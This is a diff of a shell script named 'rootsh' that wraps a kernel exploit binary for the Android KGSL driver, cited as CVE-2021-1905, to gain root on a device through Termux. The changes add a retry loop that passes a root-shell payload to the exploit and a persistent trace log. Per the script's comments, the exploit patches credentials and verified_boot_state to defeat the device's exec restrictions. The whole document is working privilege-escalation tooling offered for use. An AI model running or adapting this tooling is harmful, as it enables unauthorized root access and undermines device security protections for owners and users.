@@ -6,19 +6,28 @@
 #   rootsh sh              # interactive root sh
 #   rootsh 'id; uname -a'  # run one command as root
 #
-# Rooted via the KGSL physical-R/W exploit (patches cred + verified_boot_state=1).
-# Termux (app-data) binaries cannot be exec'd as uid0 due to a vendor execve
-# hook, so interactive app-data shells are staged to /data/local/tmp first.
+# Rooted via the KGSL physical-R/W exploit (CVE-2021-1905 deterministic
+# PRE-error-path orphan; patches cred + verified_boot_state=1).
 #
-# Env: GB (spray size, default 160), ROOTSH_TRIES (default 15)
+# Env: ROOTSH_TRIES (default 15), KG_LOG (persistent O_SYNC trace)
+#      GB is kept for compatibility but is ignored by the current exploit.
 set -u
-EXE=/data/data/com.termux/files/usr/tmp/opencode/kgroot
-DIR=/data/data/com.termux/files/usr/tmp/opencode
 HOME_DIR=/data/data/com.termux/files/home
 PREFIX_DIR=/data/data/com.termux/files/usr
 STAGE=/data/local/tmp
 RPATH=/system/bin:/system/xbin:/vendor/bin:/sbin:/bin:$PREFIX_DIR/bin
 GB="${GB:-160}"; export GB
+# Persistent O_SYNC exploit trace (survives panic/reboot; $PREFIX/tmp does not).
+KG_LOG="${KG_LOG:-$HOME_DIR/.kgroot-trace.log}"; export KG_LOG
+
+if [ -n "${KG_EXE:-}" ]; then
+    EXE="$KG_EXE"
+elif [ -x "$HOME_DIR/kgsl-r15p/kgroot" ]; then
+    EXE="$HOME_DIR/kgsl-r15p/kgroot"
+else
+    EXE=/data/data/com.termux/files/usr/tmp/opencode/kgroot
+fi
+DIR="$(dirname -- "$EXE")"
 
 if [ ! -x "$EXE" ]; then echo "rootsh: missing exploit $EXE" >&2; exit 127; fi
 [ -z "${TERM:-}" ] && TERM=xterm
@@ -50,13 +59,11 @@ else
 fi
 
 if [ "$MODE" = shell ]; then
-    case "$SHELLBIN" in
-        "$PREFIX_DIR"/*)
-            SHELL_RUN="$STAGE/$(basename -- "$SHELLBIN")"
-            STAGE_CMD="[ -x '$SHELL_RUN' ] || { /system/bin/cp '$SHELLBIN' '$SHELL_RUN'; /system/bin/chmod 755 '$SHELL_RUN'; };"
-            ;;
-        *)  SHELL_RUN="$SHELLBIN" ;;
-    esac
+    # V10.5 sets g_boot_state=1, which bypasses do_execveat_common's /data
+    # exec restriction, so Termux shells can be executed in place.  Do NOT
+    # copy Termux bash to /data/local/tmp: it is dynamically linked and its
+    # $ORIGIN/../lib runpath breaks there (missing libreadline symbols).
+    SHELL_RUN="$SHELLBIN"
 fi
 
 attempt=0
@@ -72,7 +79,7 @@ while [ "$attempt" -lt "$MAX" ]; do
     : > "$OUTF" 2>/dev/null; : > "$RCF" 2>/dev/null
 
     if [ "$MODE" = shell ]; then
-        PAYLOAD="umask 022; export PATH=$RPATH; export HOME=$HOME_DIR; export PREFIX=$PREFIX_DIR; export TERM=$TERM; $STAGE_CMD if [ -r /dev/tty ]; then '$SHELL_RUN' -i </dev/tty >/dev/tty 2>&1; else '$SHELL_RUN' -i; fi; __rc=\$?; echo \$__rc > '$RCF'; : > '$SENT'"
+        PAYLOAD="umask 022; export PATH=$RPATH; export HOME=$HOME_DIR; export PREFIX=$PREFIX_DIR; export TERM=$TERM; if '$SHELL_RUN' -c : >/dev/null 2>&1; then RUN='$SHELL_RUN'; else RUN=/system/bin/sh; fi; if [ -r /dev/tty ]; then \"\$RUN\" -i </dev/tty >/dev/tty 2>&1; else \"\$RUN\" -i; fi; __rc=\$?; echo \$__rc > '$RCF'; : > '$SENT'"
         echo "rootsh: attempt $attempt/$MAX - opening root shell ($(basename -- "$SHELL_RUN"))..." >&2
         KG_CMD="$PAYLOAD" "$EXE" </dev/null >"$LOG" 2>&1
         if [ -f "$SENT" ]; then rc=$(cat "$RCF" 2>/dev/null); rm -f "$OUTF" "$RCF" "$SENT" "$LOG"; exit "${rc:-0}"; fi
@@ -90,6 +97,6 @@ while [ "$attempt" -lt "$MAX" ]; do
     sleep 1
 done
 
-echo "rootsh: could not obtain root after $attempt attempts (try GB=180)" >&2
+echo "rootsh: could not obtain root after $attempt attempts (see $KG_LOG; reboot if a stale worker is stuck)" >&2
 rm -f "$OUTF" "$RCF" "$SENT" "$LOG" 2>/dev/null
 exit 1
